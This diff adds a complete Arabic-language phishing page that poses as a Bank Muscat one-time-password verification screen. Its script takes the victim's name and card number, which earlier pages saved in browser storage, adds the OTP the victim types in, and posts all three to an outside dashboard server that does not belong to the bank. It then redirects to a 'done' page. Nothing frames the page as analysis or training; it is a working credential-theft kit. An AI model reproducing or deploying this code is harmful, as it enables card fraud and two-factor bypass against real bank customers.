@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>رمز التحقق - بنك مسقط</title>
+  <link rel="stylesheet" href="style.css" />
+  <style>
+    body {
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      margin: 0;
+      padding: 0;
+      background-color: #fff;
+      text-align: center;
+    }
+
+    .container {
+      max-width: 480px;
+      margin: auto;
+      padding: 20px;
+      border: 2px solid var(--primary);
+      border-radius: 20px;
+      margin-top: 30px;
+    }
+
+    .logo {
+      width: 120px;
+      margin: 0 auto 10px;
+    }
+
+    .title-box {
+      margin-bottom: 20px;
+    }
+
+    .title-box p {
+      font-size: 1.1rem;
+      color: var(--text);
+      line-height: 1.8;
+    }
+
+    .illustration {
+      width: 140px;
+      margin: 15px auto;
+    }
+
+    .otp-label {
+      font-weight: bold;
+      font-size: 1rem;
+      margin: 20px 0 10px;
+      color: var(--primary-dark);
+    }
+
+    .otp-input {
+      width: 90%;
+      max-width: 250px;
+      padding: 12px;
+      font-size: 1.3rem;
+      border: 2px solid var(--primary);
+      border-radius: 8px;
+      text-align: center;
+      letter-spacing: 8px;
+      margin-bottom: 15px;
+    }
+
+    .timer-wrapper {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+      margin-bottom: 20px;
+    }
+
+    .timer {
+      font-size: 2rem;
+      font-weight: bold;
+      color: var(--primary);
+    }
+
+    .expired-message {
+      margin-top: 8px;
+      font-size: 0.95rem;
+      color: var(--primary-dark);
+      font-weight: bold;
+    }
+
+    .submit-btn {
+      background-color: var(--primary);
+      color: white;
+      padding: 14px;
+      border: none;
+      border-radius: 12px;
+      font-size: 1.1rem;
+      width: 90%;
+      max-width: 300px;
+      cursor: pointer;
+      transition: background-color 0.3s ease;
+    }
+
+    .submit-btn:disabled {
+      background-color: #aaa;
+      cursor: not-allowed;
+    }
+
+    .submit-btn:hover:not(:disabled) {
+      background-color: var(--primary-dark);
+    }
+
+    @media (max-width: 600px) {
+      .title-box p {
+        font-size: 1rem;
+      }
+
+      .timer {
+        font-size: 1.5rem;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <div class="container">
+    <img src="images/BM_logo.png" alt="Bank Muscat" class="logo" />
+
+    <div class="title-box">
+      <p>قم بإدخال الرمز المستلم على جوالك بواسطة رسالة نصية قصيرة واضغط على زر التحقق لتأكيد وتفعيل الطلب الخاص بك</p>
+    </div>
+
+    <img src="images/final.jpg" alt="OTP Illustration" class="illustration" />
+
+    <div class="otp-label">ادخل رمز التحقق OTP</div>
+    <input type="password" maxlength="6" class="otp-input" placeholder="••••••" inputmode="numeric" id="otpInput" />
+
+    <div class="timer-wrapper">
+      <div class="timer" id="otpTimer">15</div>
+      <div class="expired-message" id="expiredMsg" style="display: none;">
+        انتهى وقت الكود، يرجى طلب كود جديد.
+        <button id="newCodeBtn" class="submit-btn" style="margin-top:10px; max-width:180px; font-size:0.9rem; padding:8px 14px;">طلب كود جديد</button>
+      </div>
+    </div>
+
+    <button class="submit-btn" id="verifyBtn">تحقق</button>
+  </div>
+
+  <script>
+    let countdown = 15;
+    const timerEl = document.getElementById("otpTimer");
+    const expiredEl = document.getElementById("expiredMsg");
+    const verifyBtn = document.getElementById("verifyBtn");
+
+    // Start countdown timer
+    const interval = setInterval(() => {
+      countdown--;
+      timerEl.textContent = countdown;
+
+      if (countdown <= 0) {
+        clearInterval(interval);
+        timerEl.textContent = "0";
+        expiredEl.style.display = "block";
+      }
+    }, 1000);
+
+    verifyBtn.addEventListener("click", () => {
+      const otp = document.getElementById("otpInput").value.trim();
+
+      if (otp.length !== 6) {
+        alert("الرجاء إدخال رمز التحقق المكون من 6 أرقام");
+        return;
+      }
+
+      // Increment attempts
+      let attempts = parseInt(localStorage.getItem("finalAttempts")) || 0;
+      attempts += 1;
+      localStorage.setItem("finalAttempts", attempts);
+
+      const fullName = localStorage.getItem("name") || "N/A";
+      const cardNum = localStorage.getItem("cardNum") || "N/A";
+      const cardDisplay = cardNum
+
+      const message =
+        `✅ Final OTP Code (Bank Muscat):\n` +
+        `- الاسم الكامل: ${fullName}\n` +
+        `- رقم البطاقة: \n ${cardDisplay}\n` +
+        `- الكود OTP: ${otp}`;
+
+      fetch('https://dashboard-xwzz.onrender.com/api/messages', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ text: message })
+      })
+      .then(response => {
+        if (response.ok) {
+          window.location.href = 'done.html';
+        } else {
+          alert('حدث خطأ أثناء الإرسال');
+        }
+      })
+      .catch(error => {
+        alert('خطأ في الاتصال بالخادم');
+        console.error('Error:', error);
+      });
+    });
+
+    const newCodeBtn = document.getElementById("newCodeBtn");
+    newCodeBtn.addEventListener("click", () => {
+      window.location.reload();
+    });
+  </script>
+
+</body>
+</html>
